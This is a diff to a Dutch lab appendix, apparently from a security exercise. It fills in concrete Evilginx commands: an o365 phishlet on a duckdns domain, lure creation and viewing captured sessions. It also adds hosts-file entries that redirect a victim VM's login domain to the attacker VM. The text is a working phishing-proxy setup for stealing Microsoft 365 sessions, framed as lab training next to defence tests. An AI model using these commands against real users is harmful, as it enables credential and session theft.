@@ -87,29 +87,42 @@ roadtx describe -f .roadtools_auth
 
 ## A.4 Evilginx (Pad A)
 
-De kerncommando's in de console van Evilginx 3.3.0, gestart met `-developer`. De waarden tussen haakjes vul je zelf in.
+[PB-21]({{ '/playbooks/pb-21-aitm-evilginx/' | relative_url }}). Evilginx 3.3.0, gebouwd vanuit de broncode, met de phishlet `o365`. Vervang `<KALI-IP>` door het NAT-adres van de attacker-VM.
 
 ```
-# Basisconfiguratie
-config domain <domein>
-config ipv4 external <ip-van-de-attacker>
+# Starten (als root, wegens poort 443)
+cd ~/evilginx2
+sudo ./build/evilginx -p ./phishlets -developer
+
+# Basisconfiguratie, in de console van Evilginx
+config domain mfa4.duckdns.org
+config ipv4 external <KALI-IP>
 config autocert off
 
 # Phishlet koppelen en aanzetten
-phishlets hostname <phishlet> <domein>
-phishlets enable <phishlet>
+phishlets hostname o365 mfa4.duckdns.org
+phishlets enable o365
+blacklist off
 
 # Lure maken en de URL opvragen
-lures create <phishlet>
-lures get-url <id>
+lures create o365
+lures get-url 0
 
 # Buitgemaakte sessies bekijken
 sessions
 sessions <id>
 ```
 
-{: .todo }
-> Door de eigenaar van Pad A: de exacte waarden en de uitvoer van deze commando's.
+Op de victim, als beheerder, in `C:\Windows\System32\drivers\etc\hosts`:
+
+```
+<KALI-IP> login.mfa4.duckdns.org
+<KALI-IP> www.mfa4.duckdns.org
+```
+
+```
+ipconfig /flushdns
+```
 
 ## A.5 Verdedigingstests van Pad B
 
